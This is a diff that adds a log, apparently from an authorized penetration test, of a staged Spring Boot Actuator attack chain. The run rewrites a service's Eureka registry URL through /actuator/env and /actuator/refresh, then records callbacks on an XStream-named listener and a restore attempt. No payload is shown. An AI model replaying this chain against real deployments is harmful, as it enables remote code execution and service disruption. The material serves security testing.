@@ -1,0 +1,26 @@
+[2026-12-03T09:44:09.111Z] === 4단계 RCE 체인: env POST + refresh ===
+[2026-12-03T09:44:09.113Z] --- 게이트웨이: env POST(기본 비활성)와 refresh ---
+[2026-12-03T09:44:09.117Z] 4-env-refresh-chain POST /actuator/env                                                  -> 405        137 B      2 ms  # gateway env POST (expect 405)
+[2026-12-03T09:44:12.358Z] 4-env-refresh-chain POST /actuator/refresh                                              -> 200          2 B   3241 ms  # gateway refresh
+[2026-12-03T09:44:12.358Z] --- 회원 서비스: eureka.client.serviceUrl.defaultZone 교체 ---
+[2026-12-03T09:44:12.484Z] 4-env-refresh-chain POST /module-svc-member/actuator/env                                -> 200         75 B    125 ms  # member env POST
+[2026-12-03T09:44:13.109Z]   <<< CALLBACK 10.233.69.91  GET /xstream/apps/ HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:44:13.121Z] 4-env-refresh-chain POST /module-svc-member/actuator/refresh                            -> 200          2 B    636 ms  # member refresh
+[2026-12-03T09:44:13.121Z] 콜백 대기 65초 ...
+[2026-12-03T09:44:13.153Z]   <<< CALLBACK 10.233.69.91  POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:44:13.156Z]   <<< CALLBACK 10.233.69.91  POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:44:43.123Z]   <<< CALLBACK 10.233.69.91  PUT /xstream/apps/MODULE-SVC-MEMBER/module-svc-member-86968548bb-nx7h8:module-svc-member:8080?status=UP&lastDirtyTimestamp=1796291053118 HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:44:43.125Z]   <<< CALLBACK 10.233.69.91  POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:44:43.126Z]   <<< CALLBACK 10.233.69.91  GET /xstream/apps/ HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:44:43.158Z]   <<< CALLBACK 10.233.69.91  POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:45:13.129Z]   <<< CALLBACK 10.233.69.91  PUT /xstream/apps/MODULE-SVC-MEMBER/module-svc-member-86968548bb-nx7h8:module-svc-member:8080?status=UP&lastDirtyTimestamp=1796291083124 HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:45:13.132Z]   <<< CALLBACK 10.233.69.91  POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:45:13.140Z]   <<< CALLBACK 10.233.69.91  GET /xstream/apps/ HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:45:13.162Z]   <<< CALLBACK 10.233.69.91  POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:45:18.121Z] 콜백 11건 수신
+[2026-12-03T09:45:18.121Z] --- 되돌리기 시도(게이트웨이 경유) ---
+[2026-12-03T09:45:18.186Z] 4-env-refresh-chain POST /module-svc-member/actuator/env                                -> 200         76 B     64 ms  # restore attempt via gateway
+[2026-12-03T09:45:21.361Z]   <<< CALLBACK 10.233.69.91  DELETE /xstream/apps/MODULE-SVC-MEMBER/module-svc-member-86968548bb-nx7h8:module-svc-member:8080 HTTP/1.1  UA='Apache-HttpClient/4.5.14 (Java/11.0.33.1)'  Accept='application/json, application/*+json'
+[2026-12-03T09:45:21.394Z] 4-env-refresh-chain POST /module-svc-member/actuator/refresh                            -> 200          2 B   3207 ms  # restore attempt via gateway
+[2026-12-03T09:45:21.862Z] 회원 서비스가 레지스트리에서 이탈: False. 계속하려면 운영자가 파드를 재시작해야 한다(scripts/reset_member.sh).
+[2026-12-03T09:45:21.863Z] 저장: env-refresh-chain.json
